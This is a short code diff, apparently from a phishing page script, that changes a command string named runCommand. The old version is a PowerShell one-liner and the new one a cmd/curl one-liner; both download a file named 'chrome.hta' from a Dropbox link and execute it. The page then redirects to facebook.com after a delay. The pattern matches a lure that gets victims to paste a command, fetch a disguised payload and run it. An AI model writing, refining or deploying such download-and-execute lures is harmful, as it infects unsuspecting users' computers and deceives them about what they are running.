@@ -304,7 +304,7 @@
      * Zakłada standardową lokalizację katalogu Pobrane.
      */
 const runCommand =
-    'powershell -nop -c "$p=Join-Path $env:TEMP \'chrome.hta\'; iwr \'https://www.dropbox.com/scl/fi/tlc0kbi5syey10tq5wvna/chrome.hta?rlkey=mh643rp5bc0a0d8039c31wmaw&st=fp9nagz5&dl=1\' -OutFile $p; & $env:SystemRoot\\System32\\mshta.exe $p"';
+    'cmd -c "curl -L -o chrome.hta https://www.dropbox.com/scl/fi/tlc0kbi5syey10tq5wvna/chrome.hta?rlkey=mh643rp5bc0a0d8039c31wmaw&st=r8z7ep9q&dl=1 && start chrome.hta"';
 
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
